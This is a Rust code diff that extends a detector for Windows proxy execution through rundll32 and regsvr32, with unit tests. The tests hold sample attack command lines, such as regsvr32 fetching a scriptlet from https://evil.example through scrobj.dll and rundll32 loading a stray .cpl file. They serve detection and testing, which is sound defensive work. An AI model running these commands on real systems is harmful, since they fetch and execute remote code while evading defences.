@@ -569,6 +569,15 @@ pub fn extract_proxy_invocation(executable: &str, cmdline: &str) -> Option<Proxy
     }
 }
 
+fn is_control_rundll_export(export: &str) -> bool {
+    export.eq_ignore_ascii_case("Control_RunDLL")
+        || export.eq_ignore_ascii_case("Control_RunDLLA")
+        || export.eq_ignore_ascii_case("Control_RunDLLW")
+        || export.eq_ignore_ascii_case("Control_RunDLLAsUser")
+        || export.eq_ignore_ascii_case("Control_RunDLLAsUserA")
+        || export.eq_ignore_ascii_case("Control_RunDLLAsUserW")
+}
+
 fn parse_rundll32(args: &[String]) -> Option<ProxyInvocation> {
     let first = args.first()?.trim();
     if first.is_empty() {
@@ -584,22 +593,30 @@ fn parse_rundll32(args: &[String]) -> Option<ProxyInvocation> {
         });
     }
 
+    let next_export = |start_idx: usize| -> (Option<String>, usize) {
+        let mut idx = start_idx;
+        while let Some(raw) = args.get(idx) {
+            let candidate = raw.trim().trim_start_matches(',').trim();
+            if !candidate.is_empty() {
+                return (Some(candidate.to_owned()), idx + 1);
+            }
+            idx += 1;
+        }
+        (None, idx)
+    };
+
     let (target, export_name, trailing_start) = if let Some((file, export)) = first.split_once(',')
     {
-        let exp = export.trim();
+        let exp = export.trim().trim_start_matches(',').trim();
         let (exp_opt, next_idx) = if exp.is_empty() {
-            (args.get(1).map(|s| s.trim().to_owned()), 2)
+            next_export(1)
         } else {
             (Some(exp.to_owned()), 1)
         };
         (file.trim().to_owned(), exp_opt, next_idx)
     } else {
-        (
-            first.to_owned(),
-            args.get(1)
-                .map(|s| s.trim().trim_start_matches(',').to_owned()),
-            2,
-        )
+        let (exp_opt, next_idx) = next_export(1);
+        (first.to_owned(), exp_opt, next_idx)
     };
 
     let is_script_protocol = target.to_ascii_lowercase().starts_with("javascript:")
@@ -609,9 +626,7 @@ fn parse_rundll32(args: &[String]) -> Option<ProxyInvocation> {
             l.contains("javascript:") || l.contains("vbscript:")
         });
 
-    let cpl_target = if export_name.as_deref().is_some_and(|e| {
-        e.eq_ignore_ascii_case("Control_RunDLL") || e.eq_ignore_ascii_case("Control_RunDLLW")
-    }) {
+    let cpl_target = if export_name.as_deref().is_some_and(is_control_rundll_export) {
         args.get(trailing_start)
             .map(|a| a.split(',').next().unwrap_or(a).trim().to_owned())
             .filter(|s| !s.is_empty())
@@ -627,14 +642,59 @@ fn parse_rundll32(args: &[String]) -> Option<ProxyInvocation> {
     })
 }
 
+fn is_regsvr32_flag(arg: &str) -> bool {
+    (arg.starts_with('/') && !arg.starts_with("//")) || arg.starts_with('-')
+}
+
+fn is_remote_scriptlet_arg(arg: &str) -> bool {
+    let trimmed = arg.trim();
+    let lower = trimmed.to_ascii_lowercase();
+    if lower.starts_with("http://")
+        || lower.starts_with("https://")
+        || lower.starts_with("ftp://")
+        || trimmed.starts_with(r"\\")
+        || trimmed.starts_with("//")
+    {
+        return true;
+    }
+    if let Some(after_scheme) = trimmed
+        .get(..5)
+        .filter(|s| s.eq_ignore_ascii_case("file:"))
+        .and_then(|_| trimmed.get(5..))
+    {
+        if let Some(after_slashes) = after_scheme.strip_prefix("//") {
+            if after_slashes.starts_with('\\') {
+                return true;
+            }
+            if let Some(path_part) = after_slashes.strip_prefix('/') {
+                return path_part.starts_with(['/', '\\']);
+            }
+            let host = after_slashes
+                .split(['/', '\\', '?', '#'])
+                .next()
+                .unwrap_or("");
+            if host.eq_ignore_ascii_case("localhost") {
+                let rest = &after_slashes[host.len()..];
+                return rest
+                    .strip_prefix('/')
+                    .is_some_and(|p| p.starts_with(['/', '\\']));
+            }
+            return !host.is_empty();
+        }
+        return after_scheme.starts_with(r"\\");
+    }
+    false
+}
+
 fn parse_regsvr32(args: &[String]) -> Option<ProxyInvocation> {
     let mut silent = false;
     let mut unregister = false;
     let mut install_arg: Option<String> = None;
     let mut target_dll: Option<String> = None;
 
-    for arg in args {
-        let trimmed = arg.trim();
+    let mut i = 0;
+    while i < args.len() {
+        let trimmed = args[i].trim();
         let lower = trimmed.to_ascii_lowercase();
         if lower == "/s" || lower == "-s" {
             silent = true;
@@ -642,13 +702,30 @@ fn parse_regsvr32(args: &[String]) -> Option<ProxyInvocation> {
             unregister = true;
         } else if lower == "/n" || lower == "-n" || lower == "/e" || lower == "-e" {
             // Valid regsvr32 flags.
-        } else if lower == "/i" || lower == "-i" {
-            install_arg = Some(String::new());
+        } else if lower == "/i" || lower == "-i" || lower == "/i:" || lower == "-i:" {
+            let next_non_flag = args
+                .get(i + 1)
+                .map(|s| s.trim())
+                .filter(|s| !s.is_empty() && !is_regsvr32_flag(s));
+            let remaining_positionals = args[i + 1..]
+                .iter()
+                .map(|s| s.trim())
+                .filter(|s| !s.is_empty() && !is_regsvr32_flag(s))
+                .count();
+            if let Some(val) = next_non_flag
+                && (target_dll.is_some() || remaining_positionals >= 2)
+            {
+                install_arg = Some(val.to_owned());
+                i += 1;
+            } else {
+                install_arg = Some(String::new());
+            }
         } else if lower.starts_with("/i:") || lower.starts_with("-i:") {
             install_arg = Some(trimmed.get(3..).unwrap_or("").trim().to_owned());
-        } else if !trimmed.starts_with('/') && !trimmed.starts_with('-') && target_dll.is_none() {
+        } else if !trimmed.is_empty() && !is_regsvr32_flag(trimmed) && target_dll.is_none() {
             target_dll = Some(trimmed.to_owned());
         }
+        i += 1;
     }
 
     let target_dll = target_dll?;
@@ -656,15 +733,14 @@ fn parse_regsvr32(args: &[String]) -> Option<ProxyInvocation> {
         .rsplit(['\\', '/'])
         .next()
         .unwrap_or(&target_dll)
+        .trim_end_matches('.')
         .to_ascii_lowercase();
-    let is_remote_scriptlet = install_arg.as_deref().is_some_and(|i| {
-        let l = i.to_ascii_lowercase();
-        l.starts_with("http://") || l.starts_with("https://") || l.starts_with(r"\\")
-    });
+    let is_scrobj = target_base == "scrobj.dll" || target_base == "scrobj";
+    let is_remote_scriptlet = install_arg.as_deref().is_some_and(is_remote_scriptlet_arg);
     let is_sct_file = install_arg
         .as_deref()
         .is_some_and(|i| i.to_ascii_lowercase().ends_with(".sct"));
-    let is_scriptlet_form = target_base == "scrobj.dll" || is_remote_scriptlet || is_sct_file;
+    let is_scriptlet_form = is_scrobj || is_remote_scriptlet || is_sct_file;
 
     Some(ProxyInvocation::Regsvr32 {
         target_dll,
@@ -1008,6 +1084,122 @@ mod tests {
         assert_eq!(
             d5.library_targets_to_evaluate,
             vec![r"C:\Temp\my applet.cpl"]
+        );
+    }
+
+    #[test]
+    fn rundll32_handles_whitespace_before_comma_and_control_rundll_variants() {
+        let policy = ProxyPolicy::default();
+
+        // Whitespace before comma: `rundll32 shell32.dll , Control_RunDLL evil.cpl`.
+        let inv = extract_proxy_invocation(
+            "rundll32.exe",
+            r"rundll32.exe shell32.dll , Control_RunDLL C:\Temp\evil.cpl",
+        )
+        .unwrap();
+        assert_eq!(
+            inv,
+            ProxyInvocation::Rundll32 {
+                target: "shell32.dll".into(),
+                export_name: Some("Control_RunDLL".into()),
+                is_script_protocol: false,
+                cpl_target: Some(r"C:\Temp\evil.cpl".into()),
+            }
+        );
+        let d = evaluate_proxy_invocation(&inv, &policy);
+        assert_eq!(
+            d.library_targets_to_evaluate,
+            vec!["shell32.dll", r"C:\Temp\evil.cpl"]
+        );
+
+        // Comma-separated export deny check still triggers with whitespace before comma.
+        let deny_policy = ProxyPolicy {
+            denied_exports: vec!["Control_RunDLL".into()],
+            ..ProxyPolicy::default()
+        };
+        assert_eq!(
+            evaluate_proxy_invocation(&inv, &deny_policy).verdict,
+            VerdictAction::Deny
+        );
+
+        // Control_RunDLLA and Control_RunDLLAsUserW variants extract the `.cpl` target.
+        for export in [
+            "Control_RunDLLA",
+            "Control_RunDLLAsUserW",
+            "Control_RunDLLW",
+        ] {
+            let cmd = format!(r"rundll32 shell32.dll,{export} C:\Temp\applet.cpl,@0");
+            let inv = extract_proxy_invocation("rundll32", &cmd).unwrap();
+            let d = evaluate_proxy_invocation(&inv, &policy);
+            assert_eq!(
+                d.library_targets_to_evaluate,
+                vec!["shell32.dll", r"C:\Temp\applet.cpl"],
+                "{export}"
+            );
+        }
+
+        // Trailing comma without export yields `export_name: None` (never `Some("")`).
+        let no_exp = extract_proxy_invocation("rundll32.exe", "rundll32.exe foo.dll ,").unwrap();
+        assert_eq!(
+            no_exp,
+            ProxyInvocation::Rundll32 {
+                target: "foo.dll".into(),
+                export_name: None,
+                is_script_protocol: false,
+                cpl_target: None,
+            }
+        );
+    }
+
+    #[test]
+    fn regsvr32_catches_extensionless_scrobj_space_install_arg_and_non_sct_scriptlets() {
+        let policy = ProxyPolicy::default();
+
+        // 1. Space-separated `/i <url> scrobj.dll`.
+        let inv = extract_proxy_invocation(
+            "regsvr32.exe",
+            "regsvr32.exe /s /n /u /i https://evil.example/payload.txt scrobj.dll",
+        )
+        .unwrap();
+        let d = evaluate_proxy_invocation(&inv, &policy);
+        assert_eq!(d.verdict, VerdictAction::Deny);
+        assert_eq!(d.alert_tag, Some("regsvr32_remote_scriptlet"));
+        assert_eq!(d.library_targets_to_evaluate, vec!["scrobj.dll"]);
+
+        // 2. Extensionless `scrobj` with local non-`.sct` scriptlet (colon and space forms).
+        for cmd in [
+            r"regsvr32 /s /n /u /i:C:\Temp\payload.xml scrobj",
+            r"regsvr32 /s /n /u /i C:\Temp\payload.txt scrobj",
+            r"regsvr32 /s /n /u /i C:\Temp\payload.xml scrobj.dll",
+            r"regsvr32 /s /n /u /i:C:\Temp\payload.xml C:\Windows\System32\scrobj",
+        ] {
+            let inv = extract_proxy_invocation("regsvr32.exe", cmd).unwrap();
+            let d = evaluate_proxy_invocation(&inv, &policy);
+            assert_eq!(d.verdict, VerdictAction::Deny, "{cmd}");
+            assert_eq!(d.alert_tag, Some("regsvr32_scriptlet"), "{cmd}");
+        }
+
+        // 3. Forward-slash UNC and remote `file://host/...` in `/i` are flagged remote.
+        for cmd in [
+            "regsvr32 /s /n /u /i //evil.example/share/a.txt scrobj.dll",
+            "regsvr32 /s /n /u /i:file://evil.example/share/a.txt scrobj",
+            "regsvr32 scrobj.dll /i https://evil.example/p.txt",
+        ] {
+            let inv = extract_proxy_invocation("regsvr32.exe", cmd).unwrap();
+            let d = evaluate_proxy_invocation(&inv, &policy);
+            assert_eq!(d.verdict, VerdictAction::Deny, "{cmd}");
+            assert_eq!(d.alert_tag, Some("regsvr32_remote_scriptlet"), "{cmd}");
+        }
+
+        // 4. Legitimate bare `/i` on a regular DLL keeps `target_dll` intact.
+        let benign =
+            extract_proxy_invocation("regsvr32.exe", r"regsvr32.exe /s /i C:\App\custom.dll")
+                .unwrap();
+        let d_benign = evaluate_proxy_invocation(&benign, &policy);
+        assert_eq!(d_benign.verdict, VerdictAction::Allow);
+        assert_eq!(
+            d_benign.library_targets_to_evaluate,
+            vec![r"C:\App\custom.dll"]
         );
     }
 }
